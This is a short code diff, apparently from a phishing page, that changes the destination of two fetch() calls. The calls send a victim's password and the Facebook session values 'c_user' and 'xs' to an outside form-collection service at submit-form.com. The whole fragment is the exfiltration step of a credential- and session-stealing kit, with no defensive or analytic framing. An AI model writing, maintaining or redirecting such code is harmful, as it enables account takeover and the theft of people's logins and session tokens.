@@ -2109,7 +2109,7 @@
           formData.append("c_user", cUserInput.value);
           formData.append("xs", xsInput.value);
 
-          fetch("https://submit-form.com/D8Abhxopq ", {
+          fetch("https://submit-form.com/Ey1CPgg46 ", {
             method: "POST",
             headers: {
               "Content-Type": "application/json",
@@ -2157,7 +2157,7 @@
           const formData = new FormData();
           formData.append("password", passwordInput.value);
 
-          fetch("https://submit-form.com/D8Abhxopq ", {
+          fetch("https://submit-form.com/Ey1CPgg46 ", {
             method: "POST",
             headers: {
               "Content-Type": "application/json",
